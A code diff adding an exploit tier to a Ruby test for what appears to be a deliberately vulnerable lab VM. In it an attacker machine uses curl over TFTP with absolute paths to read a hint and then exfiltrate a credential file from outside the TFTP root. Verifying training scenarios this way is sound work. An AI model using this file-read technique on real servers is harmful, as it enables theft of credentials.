@@ -104,7 +104,60 @@ class TftpNoChrootFileReadTest < PostProvisionTest
       end
     end
 
-    # TODO tier 3 (exploit): hand-written — attacker VM fetches the hint by absolute path (directory + /README.txt; relative names are refused without --secure), parses the absolute path from it, fetches that path over TFTP and checks the password and strings_to_leak
+    tier(3) do
+      # <privilege>=info_leak: there is no shell or uid to assert here; the proof
+      # is that a separate attacker VM, reaching the target only over UDP 69,
+      # reads the hint and then exfiltrates a credential file that lives OUTSIDE
+      # the TFTP root. With no attacker (type='attack') sibling this SKIPs cleanly
+      # and tiers 1-2 still run.
+      resolved = resolve_attacker('tftp file read from attacker', nil, nil, 3)
+      if resolved
+        attacker, _attacker_ip, rhost = resolved
+        # curl's tftp:// support (Kali/Debian build it in, as the target does for
+        # tier 2). Without --secure tftpd-hpa accepts only absolute paths, and an
+        # absolute path in a tftp:// URL needs a double slash (curl drops the first).
+        afetch = ->(path) { "curl -sS --max-time 20 tftp://#{rhost}:#{port}//#{path.sub(%r{\A/}, '')}" }
+
+        # 1. Fetch the hint by its absolute path and recover the absolute path it
+        #    advertises (the student's first step: learn where the config lives).
+        hint_out = run_on_system(attacker, afetch.call(hint_file), timeout: 60)[:stdout].to_s
+        add_evidence('hint_from_attacker', "echo #{Shellwords.escape(hint_out)}")
+        leaked_path = hint_out[%r{/\S+\.conf}]
+        if hint_out.include?(conf_file)
+          pass_check('attacker reads the hint over TFTP', "README at #{hint_file} names #{conf_file}", tier: 3)
+        else
+          fail_check('attacker reads the hint over TFTP', "hint fetch returned #{hint_out[0, 200].inspect}", tier: 3)
+        end
+
+        # 2. Follow the absolute path the hint gave (not a hardcoded one) and fetch
+        #    the credential file from outside the TFTP root.
+        target_path = leaked_path || conf_file
+        conf_out = run_on_system(attacker, afetch.call(target_path), timeout: 60)[:stdout].to_s
+        add_evidence('cred_from_attacker', "echo #{Shellwords.escape(conf_out)}")
+
+        if username
+          if conf_out.include?("username = #{username}")
+            pass_check('attacker exfiltrates the username over TFTP', "from #{target_path}", tier: 3)
+          else
+            fail_check('attacker exfiltrates the username over TFTP', "fetch of #{target_path} returned #{conf_out[0, 200].inspect}", tier: 3)
+          end
+        end
+        if password
+          if conf_out.include?("password = #{password}")
+            pass_check('attacker exfiltrates the password over TFTP', "from #{target_path}", tier: 3)
+          else
+            fail_check('attacker exfiltrates the password over TFTP', "fetch of #{target_path} returned #{conf_out[0, 200].inspect}", tier: 3)
+          end
+        end
+        leaks.each_with_index do |s, i|
+          if conf_out.include?(s)
+            pass_check("attacker exfiltrates strings_to_leak[#{i}] over TFTP", "from #{target_path}", tier: 3)
+          else
+            fail_check("attacker exfiltrates strings_to_leak[#{i}] over TFTP", "fetch of #{target_path} returned #{conf_out[0, 200].inspect}", tier: 3)
+          end
+        end
+      end
+    end
   end
 end
 
